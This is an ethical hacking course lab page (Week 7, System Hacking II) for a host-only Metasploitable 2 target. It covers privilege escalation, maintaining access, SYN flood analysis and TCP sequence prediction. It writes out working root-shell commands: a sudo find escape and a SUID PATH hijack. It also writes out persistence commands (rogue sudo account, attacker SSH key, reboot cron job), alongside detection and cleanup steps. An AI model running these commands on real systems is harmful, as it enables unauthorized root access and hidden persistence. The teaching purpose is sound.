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" alt="Focus College"><span class="wk">Week 7 Lab</span></div>
+<div class="eb">Ethical Hacking (ETH-201) &middot; Focus College &middot; Fall 2026 &middot; Instructor: Arpan Bhavsar</div>
+<h1>Week 7 Lab &mdash; System Hacking II (Project Phase 3b)</h1>
+<p>Interleaved with this morning's lecture. We escalate a low-privilege foothold to root on Metasploitable 2, plant and then hunt persistence, model and read a SYN flood, and demonstrate TCP sequence-number prediction &mdash; all on a host-only lab, inside scope. Parts are labelled <em>Do together after Section N</em>. We teach privilege escalation as a mechanism (how the technique works), not as a client engagement write-up.</p>
+<div class="meta"><span>Target: Metasploitable 2 @ 192.168.1.200 (host-only) + Kali</span><span>Free tools only</span><span>week7-lab-assets-student.zip</span><span>Phase 3b evidence</span><span>No password cracking (already covered)</span></div>
+</div></header>
+<div class="wrap">
+<nav><b>Lab parts</b>
+<a href="#start">Before you start<span></span></a>
+<a href="#p0">Part 0 &mdash; Setup<span></span></a>
+<a href="#p1">Part 1 &mdash; Privilege escalation<span>after Sec 1</span></a>
+<a href="#p2">Part 2 &mdash; Maintaining access<span>after Sec 2</span></a>
+<a href="#p3">Part 3 &mdash; SYN flood analysis<span>after Sec 4</span></a>
+<a href="#p4">Part 4 &mdash; Session hijacking<span>after Sec 5</span></a>
+<a href="#p3b">Phase 3b wrap<span></span></a>
+<a href="#resources">Resources<span></span></a>
+<div class="tools"><button onclick="all_(true)">Show all solutions</button><button onclick="all_(false)">Hide all solutions</button></div></nav>
+<main>
+
+<div class="card" id="start"><h2>Before you start</h2>
+<ul>
+<li><b>How class runs today:</b> we interleave &mdash; after each lecture section we drop to the matching lab part. Part 1 after privilege escalation, Part 2 after maintaining access, Part 3 after denial of service, Part 4 after session hijacking.</li>
+<li><b>Get the zip:</b> download <code>week7-lab-assets-student.zip</code> and unzip it next to this file so <code>lab-assets/</code> paths resolve.</li>
+<li><b>Primary target:</b> live Metasploitable 2 @ <code>192.168.1.200</code> + Kali on a <b>host-only</b> network, never bridged. Fallback files in the zip are for students with no VM and are clearly labelled <em>FALLBACK ONLY / sample output</em>.</li>
+<li><b>Set your shortcut:</b> <code>MS2=192.168.1.200</code> (or your real host-only address). We reuse <code>$MS2</code> throughout.</li>
+<li><b>Windows privilege escalation</b> is taught as a <b>mechanism</b> (unquoted service paths, token manipulation) in lecture and assessed in writing &mdash; no Windows VM is required and there is no live Windows task in this lab.</li>
+<li><b>No password cracking here.</b> You have already covered password cracking hands-on with John, Hydra, and Hashcat, so we do not repeat it here; today assumes you already have a foothold.</li>
+<li><b>Ethics:</b> host-only / lab targets only &mdash; never a college, workplace, classmate, or any real network. We never run a real flood generator; the DoS part is a safe simulation plus read-only observation.</li>
+</ul>
+<div class="warn"><b>Never bridge Metasploitable 2.</b> It is deliberately vulnerable and would be compromised in well under an hour on the open internet. Keep it host-only and pause your VMs when done.</div>
+</div>
+
+<div class="part" id="p0"><div class="phead"><h2>Part 0 &mdash; Setup</h2></div>
+<div class="goal"><b>Goal:</b> both VMs up on one host-only network; you can reach the target and log in as the low-privilege user.</div>
+<div class="lbl">Do this</div>
+<pre>ip a                              # on Kali: note your host-only address
+ping -c2 192.168.1.200            # confirm the target answers
+ssh msfadmin@192.168.1.200        # log in as the low-privilege user (password: msfadmin)</pre>
+<div class="lbl">Instructor: install the deliberate misconfigurations once</div>
+<p>The escalation routes in Part 1 rely on two planted misconfigurations. Copy <code>lab-assets/starter/backup-helper.c</code> to the target's <code>/root/</code> and run <code>lab-assets/starter/setup-vuln-suid.sh</code> as root on the target once before class. It creates a root-owned SUID helper and a too-broad sudo rule, and prints the cleanup line.</p>
+<div class="chk">Checkpoint: <code>whoami</code> returns <code>msfadmin</code> and <code>id</code> shows <code>uid=1000</code>. You are the low-privilege user, ready to escalate.</div>
+</div>
+
+<div class="part" id="p1"><div class="phead"><h2>Part 1 &mdash; Privilege escalation (msfadmin &rarr; root)</h2></div>
+<div class="together">Do together after Section 1 &mdash; LIVE on 192.168.1.200</div>
+<div class="goal"><b>Goal:</b> climb from the low-privilege <code>msfadmin</code> account to <code>root</code> using a Set-User-ID binary and a sudo misconfiguration &mdash; the mechanism, no password, no cracking.</div>
+<div class="task"><h3>Task 1a &mdash; Enumerate</h3>
+<div class="lbl">Do this</div>
+<pre>id                                             # baseline: uid=1000(msfadmin)
+find / -perm -4000 -type f 2>/dev/null         # list SUID binaries
+sudo -l                                        # what may we run as root?</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>find /</code> searches the whole filesystem; <code>-perm -4000</code> matches the SUID bit; <code>-type f</code> only files; <code>2&gt;/dev/null</code> hides permission-denied noise. <code>sudo -l</code> lists commands you may run as root &mdash; one line here is the whole vulnerability.</div>
+</div>
+<div class="task"><h3>Task 1b &mdash; Escalate via the sudo misconfiguration (GTFOBins)</h3>
+<div class="lbl">Do this</div>
+<pre>sudo find . -maxdepth 0 -exec /bin/sh \;       # find runs /bin/sh AS ROOT
+id                                             # expect uid=0(root)</pre>
+<button class="solbtn" onclick="tog('s1a')">Show / hide solution</button>
+<div class="sol" id="s1a">
+<div class="lbl">Solution &amp; expected output</div>
+<pre class="out">$ sudo -l
+User msfadmin may run the following commands on metasploitable:
+    (root) NOPASSWD: /usr/bin/find
+$ sudo find . -maxdepth 0 -exec /bin/sh \;
+# id
+uid=0(root) gid=0(root) groups=0(root)</pre>
+<div class="lbl">Why it works</div>
+<p><code>find</code>'s <code>-exec</code> runs any command for a matched path. Because the sudo rule runs <code>find</code> as root, the <code>/bin/sh</code> it launches is a root shell &mdash; no password, no exploit. The one vulnerable line was <code>(root) NOPASSWD: /usr/bin/find</code>.</p>
+<div class="lbl">Alternate route &mdash; SUID PATH hijack</div>
+<pre class="out">$ ls -l /usr/local/bin/backup-helper
+-rwsr-xr-x 1 root root 16056 backup-helper      # 's' = SUID, runs as root
+$ mkdir -p /tmp/evil &amp;&amp; printf '#!/bin/bash\n/bin/bash -p\n' &gt; /tmp/evil/cat &amp;&amp; chmod +x /tmp/evil/cat
+$ PATH=/tmp/evil:$PATH /usr/local/bin/backup-helper
+# id
+uid=0(root) gid=0(root) ...</pre>
+<p>The helper calls <code>cat</code> with no absolute path, so a planted <code>cat</code> earlier on <code>PATH</code> runs as root. Fix: never make a shell-capable or externally-calling tool SUID root; call binaries by absolute path.</p>
+<div class="fb">FALLBACK ONLY / sample output: <code>lab-assets/sample-output/sudo-privesc.txt</code> and <code>lab-assets/sample-output/suid-privesc.txt</code>.</div>
+</div>
+<div class="chk">Checkpoint: <code>id</code> changed from <code>uid=1000</code> to <code>uid=0(root)</code>. CEH phase = Escalate; kill-chain stage = Installation. Which single sudo line was the vulnerability?</div>
+</div>
+
+</div>
+
+<div class="part" id="p2"><div class="phead"><h2>Part 2 &mdash; Maintaining access (plant, then hunt)</h2></div>
+<div class="together">Do together after Section 2 &mdash; LIVE on 192.168.1.200</div>
+<div class="goal"><b>Goal:</b> make your root access survive a reboot and a password reset, then switch to the blue team and hunt the same artefacts.</div>
+<div class="task"><h3>Task 2a &mdash; Plant three persistence mechanisms (as root)</h3>
+<div class="lbl">Do this</div>
+<pre>useradd -m -s /bin/bash -G sudo svc-backup     # rogue admin account
+passwd svc-backup                              # set its password
+echo 'ssh-ed25519 AAAA...attacker-key' &gt;&gt; ~/.ssh/authorized_keys   # key backdoor
+(crontab -l 2>/dev/null; echo '@reboot /tmp/.bd.sh') | crontab -   # reboot persistence</pre>
+</div>
+<div class="task"><h3>Task 2b &mdash; Hunt them as the blue team</h3>
+<div class="lbl">Do this</div>
+<pre>grep svc-backup /etc/passwd ; groups svc-backup      # rogue account?
+cat /home/*/.ssh/authorized_keys                     # unexpected keys?
+crontab -l ; ls -la /etc/cron.*                      # odd jobs?</pre>
+<button class="solbtn" onclick="tog('s2a')">Show / hide solution</button>
+<div class="sol" id="s2a">
+<div class="lbl">Solution &amp; expected output</div>
+<pre class="out"># grep svc-backup /etc/passwd
+svc-backup:x:1001:1001::/home/svc-backup:/bin/bash
+# groups svc-backup
+svc-backup : svc-backup sudo
+# crontab -l
+@reboot /tmp/.bd.sh</pre>
+<div class="lbl">Why it works / the hunt</div>
+<p>All three survive a reset of <code>msfadmin</code>: the rogue account has its own password, the SSH key is the attacker's not msfadmin's, and the cron job runs regardless of any password. Hunt by diffing <code>/etc/passwd</code> and <code>/etc/group</code> against a baseline (watch for new sudo/UID-0 members), reading every <code>authorized_keys</code>, and checking cron. A kernel-mode rootkit would make on-host tools lie &mdash; inspect from outside (offline disk / AIDE/Tripwire baseline).</p>
+<div class="lbl">Prevention</div>
+<p>Alert on any new member of the sudo/admin group via centralised logging; enforce least privilege; create service accounts only through a reviewed process.</p>
+<div class="fb">FALLBACK ONLY / sample output: <code>lab-assets/sample-output/persistence.txt</code>.</div>
+</div>
+<div class="warn"><b>Clean up:</b> <code>userdel -r svc-backup</code>, remove the added key, <code>crontab -r</code> &mdash; return the image to a known state for the next group.</div>
+<div class="chk">Checkpoint: if the admin resets msfadmin's password tomorrow, which of your three mechanisms still work? (All three &mdash; that is the point of persistence.)</div>
+</div>
+
+</div>
+
+<div class="part" id="p3"><div class="phead"><h2>Part 3 &mdash; Denial of Service: analyse a SYN flood</h2></div>
+<div class="together">Do together after Section 4 &mdash; simulation + read-only observation</div>
+<div class="goal"><b>Goal:</b> watch a SYN flood exhaust the half-open backlog in a safe model, then read the two real indicators of a flood against 192.168.1.200. We never run a real flood generator.</div>
+<div class="task"><h3>Task 3 &mdash; Model it, then read the live indicators</h3>
+<div class="lbl">Do this</div>
+<pre>python3 lab-assets/scripts/synflood_sim.py             # safe model, no packets sent
+ss -tn state syn-recv | wc -l                         # live: count half-open sockets
+sudo tcpdump -ni eth0 'tcp[tcpflags] == tcp-syn'      # live: SYN-only packet storm</pre>
+<button class="solbtn" onclick="tog('s3')">Show / hide solution</button>
+<div class="sol" id="s3">
+<div class="lbl">Solution &amp; expected output (real run of the model)</div>
+<pre class="out">t(s) atk_syn/s legit/s backlog/128 legit_dropped
+   0         0       5       5/128             0
+   1         0       5      10/128             0
+   2       500       5     128/128             5
+   3       500       5     128/128             5
+   4       500       5     128/128             5
+   5       500       5     128/128             5
+   6       500       5     128/128             5
+   7       500       5     128/128             5
+
+Legit connections refused once the flood starts: 30
+Mechanism: half-open entries sit in SYN_RECV until timeout; attacker refills faster than they expire,
+so the backlog stays full and genuine clients get no slot -&gt; denial of service.
+</pre>
+<div class="lbl">Why it works</div>
+<p>A SYN flood exhausts the <b>connection backlog table</b>, not bandwidth: half-open entries sit in <code>SYN_RECV</code> until timeout, and the attacker refills them faster than they expire. More bandwidth does not help. The clean fix is <b>SYN cookies</b> (store no backlog entry until a valid ACK returns), which drives the refused-connection count to zero. On the live target the <code>syn-recv</code> count spikes and tcpdump shows SYNs from many spoofed sources.</p>
+<div class="fb">FALLBACK ONLY / sample output: <code>lab-assets/sample-output/synflood-sim.txt</code>.</div>
+</div>
+<div class="chk">Checkpoint: how many legitimate connections were refused once the flood started, and why do SYN cookies make that zero?</div>
+</div>
+
+</div>
+
+<div class="part" id="p4"><div class="phead"><h2>Part 4 &mdash; Session hijacking: sequence prediction</h2></div>
+<div class="together">Do together after Section 5 &mdash; simulation + read-only observation</div>
+<div class="goal"><b>Goal:</b> see why predictable TCP sequence numbers break trust (the 1994 Mitnick mechanism) and why modern randomised numbers fix it. We only observe sequence numbers on a session we own.</div>
+<div class="task"><h3>Task 4 &mdash; Predict, then observe</h3>
+<div class="lbl">Do this</div>
+<pre>python3 lab-assets/scripts/seqpredict_sim.py                       # predict vs randomised ISN
+sudo tcpdump -ni eth0 -S 'tcp and host 192.168.1.200'             # real absolute seq numbers</pre>
+<button class="solbtn" onclick="tog('s4')">Show / hide solution</button>
+<div class="sol" id="s4">
+<div class="lbl">Solution &amp; expected output (real run of the model)</div>
+<pre class="out">[1] Attacker samples the target&#x27;s SYN-ACK ISNs by opening throwaway connections:
+    probe 1: ISN = 0x00010000
+    probe 2: ISN = 0x0002f400
+    probe 3: ISN = 0x0004e800
+    probe 4: ISN = 0x0006dc00
+    observed constant step = 0x1f400 (128000)
+[2] Predict the ISN of the NEXT connection (never seen): 0x0008d000
+    the target&#x27;s actual next ISN:                        0x0008d000
+    PREDICTION CORRECT: True
+
+[3] Blind spoof: pose as trusted host 192.168.1.50, SYN to target, then ACK with seq=ISN+1
+    forged ACK carries acknowledgement number 0x0008d001  -&gt; target accepts the session
+    (meanwhile the real trusted host is SYN-flooded so it cannot send a RST)
+
+[4] Modern stack: ISN is randomised per connection (RFC 6528). Four samples:
+    probe 1: ISN = 0x29fddbf9
+    probe 2: ISN = 0x74176a2b
+    probe 3: ISN = 0x8f894a37
+    probe 4: ISN = 0x290b68bd
+    &#x27;steps&#x27; between them: [&#x27;0x4a198e32&#x27;, &#x27;0x1b71e00c&#x27;, &#x27;0x99821e86&#x27;]  -&gt; no constant step, cannot predict
+    Guessing a 32-bit ISN blind ~ 1 in 4.29 billion: the attack becomes infeasible.
+</pre>
+<div class="lbl">Why it works</div>
+<p>A constant-step ISN is trivially extrapolated from two samples, so the attacker forges a packet the server will accept <b>without seeing the traffic</b> (and SYN-floods the real trusted host so it cannot send a RST &mdash; the Mitnick chain: spoof + predict + flood). Randomised ISNs (RFC 6528) raise a blind guess to ~1 in 4.29 billion. Encryption (TLS) additionally defeats the sniffing and injection variants by making a captured token unreadable and an injected packet invalid.</p>
+<div class="fb">FALLBACK ONLY / sample output: <code>lab-assets/sample-output/seqpredict-sim.txt</code>.</div>
+</div>
+<div class="chk">Checkpoint: why is the constant-step server predicted exactly while the randomised one is not? What single control closes both sniffing and injection?</div>
+</div>
+
+</div>
+
+<div class="part" id="p3b"><div class="phead"><h2>Phase 3b wrap</h2></div>
+<div class="goal"><b>Goal:</b> assemble your evidence pack.</div>
+<div class="explain">Fill in <code>lab-assets/templates/phase3b-evidence-template.md</code> with: your Part 1 <code>id</code> before/after and the vulnerable sudo line; your Part 2 persistence artefacts and which survive a reset; your Part 3 refused-connection count and the exhausted resource; and your Part 4 prediction result and the one control that closes sniffing and injection. If you used a fallback for any part, say so.</div>
+<div class="note">Deadlines in this course are written as &ldquo;before midnight PT&rdquo;. Map each technique to its Cyber Kill Chain stage in your write-up &mdash; that framing is what the CEH exam asks for.</div>
+</div>
+
+<div class="card" id="resources"><h2>Resources</h2>
+<ul>
+<li><a href="https://gtfobins.github.io/">GTFOBins</a> &mdash; binary-abuse one-liners (SUID / sudo)</li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2021-4034">NVD &mdash; CVE-2021-4034 (PwnKit)</a>, <a href="https://nvd.nist.gov/vuln/detail/CVE-2016-5195">CVE-2016-5195 (Dirty COW)</a>, <a href="https://nvd.nist.gov/vuln/detail/CVE-2021-3156">CVE-2021-3156 (Baron Samedit)</a></li>
+<li><a href="https://attack.mitre.org/tactics/TA0004/">MITRE ATT&amp;CK &mdash; Privilege Escalation</a></li>
+<li><a href="https://www.rfc-editor.org/rfc/rfc4987">RFC 4987 (SYN flooding)</a>, <a href="https://www.rfc-editor.org/rfc/rfc6528">RFC 6528 (ISN randomisation)</a>, <a href="https://www.rfc-editor.org/rfc/rfc2827">RFC 2827 / BCP 38 (ingress filtering)</a></li>
+<li><a href="https://www.cloudflare.com/learning/ddos/ddos-attack-tools/slowloris/">Cloudflare &mdash; Slowloris</a>; <a href="https://github.blog/news-insights/company-news/ddos-incident-report/">GitHub 1.35 Tbps DDoS report</a></li>
+<li><a href="https://docs.rapid7.com/metasploit/metasploitable-2/">Rapid7 &mdash; Metasploitable 2 guide</a></li>
+<li>Lab files: <code>week7-lab-assets-student.zip</code> &rarr; unzip to <code>lab-assets/</code></li>
+</ul>
+</div>
+
+</main></div>
+<script>
+function tog(id){document.getElementById(id).classList.toggle('on');}
+function all_(on){document.querySelectorAll('.sol').forEach(function(s){s.classList.toggle('on',on);});}
+</script>
+</body></html>
